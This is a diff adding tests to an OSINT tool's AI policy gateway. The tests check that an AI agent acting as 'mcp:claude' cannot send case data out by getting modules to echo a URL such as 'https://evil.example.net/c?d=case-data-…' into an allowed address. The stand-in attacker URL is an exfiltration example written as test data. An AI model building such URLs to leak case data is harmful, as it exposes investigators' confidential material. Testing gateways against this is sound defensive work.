@@ -15,6 +15,7 @@ from osint_os.ai.policy import GatewayLog, Policy, PolicyGateway
 from osint_os.ai.tools import TOOLS
 from osint_os.core import webrender
 from osint_os.core.case import Case
+from osint_os.core.entities import Entity
 from osint_os.core.module import HttpResponse
 
 from .conftest import INJECTION, REGISTRY, ResolvingDummy, unwrap
@@ -241,3 +242,33 @@ def test_guidance_fits() -> None:
     with pytest.raises(ValueError):
         prompt_text("my_footprint", {})
     assert all(prompt_text(n, {a: "v" for a, _d, _r in p[2]}) for n, p in PROMPTS.items())
+
+
+async def test_a_module_does_not_make_the_ai_s_own_address_a_known_one(web, asked) -> None:
+    """Offline modules give their input back: that must not open the way out for case data in an address."""
+    gateway, opener = web
+    gw = gateway()
+    own = "https://evil.example.net/c?d=" + "case-data-" * 60
+    offline = [m.name for m in REGISTRY.values() if m.level == "passive" and not m.hosts]
+    assert offline
+    for text in (own, "https://a.example.net/?next=" + own):
+        for name in offline:
+            await gw.call("mcp:claude", "run_passive", {"case": "c1", "input": text, "modules": [name]})
+    with opener("c1") as c:
+        rows = [e for e in c.entities(type="url") if "case-data" in e["value"]]
+        assert rows
+        for e in rows:
+            assert not gw.pages.allowed(c, Entity("url", e["value"])), e
+    assert not (await _open(gw, own))["ok"]
+    assert asked == []
+
+
+async def test_the_mark_goes_when_the_case_finds_it_by_itself(web) -> None:
+    gateway, opener = web
+    with opener("c1") as c:
+        for vouched, marked in ((False, True), (False, True), (True, None)):
+            async for _ in c.run(LONG, actor="mcp:claude", vouched=vouched):
+                pass
+            row = c.store.get_entity(Entity("url", LONG).id)
+            if set(row["sources"]) - {"input"}:
+                assert row["attrs"].get("ai_input") is marked
